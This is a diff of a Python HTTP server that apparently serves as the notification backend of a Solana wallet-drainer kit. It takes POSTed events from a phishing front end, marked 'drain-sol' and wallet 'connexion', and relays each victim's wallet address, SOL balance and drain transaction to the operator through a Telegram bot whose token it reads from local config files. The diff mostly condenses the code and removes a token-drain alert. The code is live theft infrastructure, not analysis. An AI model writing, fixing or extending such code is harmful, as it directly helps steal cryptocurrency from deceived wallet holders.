@@ -3,10 +3,7 @@ import json, os, urllib.request
 from datetime import datetime
 from http.server import ThreadingHTTPServer, BaseHTTPRequestHandler
 
-PORT = 8080
-HOST = "0.0.0.0"
-BOT_TOKEN = ""
-CHAT_ID = ""
+PORT = 8080; HOST = "0.0.0.0"; BOT_TOKEN = ""; CHAT_ID = ""
 
 for fn in (".env", "bot.txt", "config.txt"):
  if os.path.exists(fn):
@@ -14,8 +11,7 @@ for fn in (".env", "bot.txt", "config.txt"):
  for line in open(fn, "r", encoding="utf-8", errors="ignore"):
  line = line.strip()
  if not line or line.startswith("#") or "=" not in line: continue
- k, v = line.split("=", 1)
- k = k.strip().upper(); v = v.strip().strip('"').strip("'")
+ k, v = line.split("=", 1); k = k.strip().upper(); v = v.strip().strip('"').strip("'")
  if k in ("BOT_TOKEN","TOKEN") and not BOT_TOKEN: BOT_TOKEN = v
  if k in ("CHAT_ID","CHATID","CHAT") and not CHAT_ID: CHAT_ID = v
  except Exception: pass
@@ -50,11 +46,8 @@ def build_message(kind, data):
  bal = live_sol_balance(wallet) if wallet else "0.0000"
  now = datetime.now().strftime("%H:%M:%S")
  tx = str(data.get("tx") or "")
- count = data.get("count")
  if kind == "drain-sol":
  return "⚡ <b>SOL ENVOYÉ</b>\n👤 <code>%s</code>\n💰 %s SOL\n📝 <code>%s</code>\n🕒 %s" % (wallet, bal, tx[:32]+"..." if len(tx)>32 else tx, now)
- if kind == "drain-tokens":
- return "💎 <b>TOKENS ENVOYÉS</b>\n👤 <code>%s</code>\n🔢 %s tokens\n🕒 %s" % (wallet, count or 0, now)
  return "🧠 <b>CONNEXION</b>\n👤 <code>%s</code>\n💰 %s SOL\n🕒 %s" % (wallet or "-", bal, now)
 
 class Handler(BaseHTTPRequestHandler):
@@ -78,13 +71,11 @@ class Handler(BaseHTTPRequestHandler):
  if path == "/health": return self._json(200, {"ok": True})
  return self._json(404, {"error":"not found"})
  def do_POST(self):
- path = self.path.split("?")[0].strip("/").lower()
  length = int(self.headers.get("Content-Length") or 0)
  raw = self.rfile.read(length) if length else b"{}"
  try: data = json.loads(raw.decode() or "{}")
  except Exception: data = {}
- kind = data.get("type") or data.get("kind") or data.get("event") or "wallet"
- kind = str(kind).lower().replace("_","-")
+ kind = str(data.get("type") or "wallet").lower().replace("_","-")
  msg = build_message(kind, data)
  print("[NOTIF]", kind, "|", data.get("wallet","-"))
  send_telegram(msg)
@@ -92,8 +83,7 @@ class Handler(BaseHTTPRequestHandler):
 
 def run():
  print("Server -> http://localhost:%d" % PORT)
- if not BOT_TOKEN or not CHAT_ID:
- print("ATTENTION: BOT_TOKEN / CHAT_ID non definis - notifs Telegram desactivees.")
+ if not BOT_TOKEN or not CHAT_ID: print("ATTENTION: BOT_TOKEN/CHAT_ID vides - Telegram off.")
  srv = ThreadingHTTPServer((HOST, PORT), Handler)
  try: srv.serve_forever()
  except KeyboardInterrupt: print("\nStop.")
